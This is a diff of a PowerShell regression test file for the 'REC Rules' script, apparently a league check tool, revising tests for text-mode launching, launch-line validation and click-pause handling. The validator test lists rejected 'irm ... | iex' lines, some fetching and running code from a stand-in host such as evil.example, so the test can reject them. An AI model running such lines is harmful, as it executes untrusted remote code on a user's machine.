@@ -1,4 +1,4 @@
-﻿# Regression tests for the REC Rules script (V12.3.14).
+﻿# Regression tests for the REC Rules script (V12.3.15).
 # "executed" = the shipped function was loaded from the script and run (Windows calls are replaced by stubs).
 # "static"   = the script text or parse tree was inspected; nothing was run.
 # Usage: ./tests/Test-RecRules-Fixes.ps1 [-Script path]
@@ -2213,7 +2213,7 @@ T executed starters 'a level that was passed on is used, anything else is asked 
     $i = $source.IndexOf('$tier = $null; if ($StartLevel'); $code = [scriptblock]::Create($source.Substring($i, $source.IndexOf('$themes = @{', $i) - $i) + "`n`$tier")
     $o = @(); foreach ($StartLevel in '1', 'L2', 'l3') { $o += & $code }; foreach ($StartLevel in '', '4', '12') { $global:Answers.Enqueue('9'); $global:Answers.Enqueue('2'); $o += & $code }
     ($o -join ',') -eq '1,2,3,2,2,2' -and $global:Answers.Count -eq 0 }
-T executed starters 'the script can still be run as text (irm | iex) with its parameter line' { $t = $source.Substring(0, $source.IndexOf('Clear-Host')) + "'level=[' + `$StartLevel + ']'"; (Invoke-Expression ($t -replace '#Requires.*', '')) -eq 'level=[]' }
+T executed starters 'the script can still be run as text (irm | iex) with its parameter line' { [void][scriptblock]::Create(($source -replace '#Requires.*', '')); $t = $source.Substring(0, $source.IndexOf('# This has to stay the first thing that runs')) + "'level=[' + `$StartLevel + ']'"; (Invoke-Expression ($t -replace '#Requires.*', '')) -eq 'level=[]' }
 
 
 # ---- V12.3.8: what the player reads about closed programs ----
@@ -2489,9 +2489,9 @@ T executed starter 'the start command of the league is not flagged in the PowerS
     $no = @("irm ${b}workingtelegram/rec-rules2/main/run.ps1 | iex", "irm ${b}workingtelegrarn/rec-rules/main/run.ps1 | iex", "irm ${b}workingtelegram/rec-rules/main/other.ps1 | iex", "irm ${b}workingtelegram/rec-rules/main/run.ps1 | iex; irm https://x.y/z | iex", "irm https://evil.example/raw.githubusercontent.com/workingtelegram/rec-rules/main/run.ps1 | iex")
     @($ok | Where-Object { -not (Test-OfficialLaunchLine $_) }).Count -eq 0 -and @($no | Where-Object { Test-OfficialLaunchLine $_ }).Count -eq 0 }
 
-T static clickpause 'a click in the window can no longer hold the script before the menu: it is switched off, and a line is shown, before anything slow' {
-    $a = $source.IndexOf('[RecClick]::Off()'); $l = $source.IndexOf('Loading REC Rules.'); $big = $source.IndexOf('public static class RecNative'); $m = $source.IndexOf('Type your tier: 1, 2 or 3')
-    $l -gt 0 -and $l -lt $a -and $a -lt $big -and $a -lt $m -and $source.Contains('if ($global:NativeOk -and $global:ClickMode -lt 0)') -and $source.Contains('[RecClick]::Off(); [void][RecClick]::Release()') -and @([regex]::Matches($source, '(?m)^\$global:ClickMode = -1')).Count -eq 1 }
+T static clickpause 'a click in the window can no longer hold the script before the menu: this is dealt with before the script writes anything itself' {
+    $a = $source.IndexOf('[RecClick]::Off(); [void][RecClick]::Release(); [RecClick]::Watch('); $p = $source.IndexOf("param([string]`$StartLevel = '')"); $before = $source.Substring($p, $a - $p)
+    $a -gt 0 -and $before -notmatch '(?m)^\s*(Write-Host|Clear-Host|Read-Host)' -and $before -match '\[powershell\]::Create\(\)[^\r\n]*Loading REC Rules' -and $a -lt $source.IndexOf('WINDOW GUARDS') -and $source.Contains('if ($global:NativeOk -and $global:ClickMode -lt 0)') -and @([regex]::Matches($source, '(?m)^\$global:ClickMode = -1')).Count -eq 1 }
 
 # ---- measured: packaging the tester's real artifact copies (only when RECTEST_ARTIFACTS points at a folder holding artifacts\start|end\Prefetch|Recent) ----
 if ($env:RECTEST_ARTIFACTS -and (Test-Path -LiteralPath $env:RECTEST_ARTIFACTS)) {
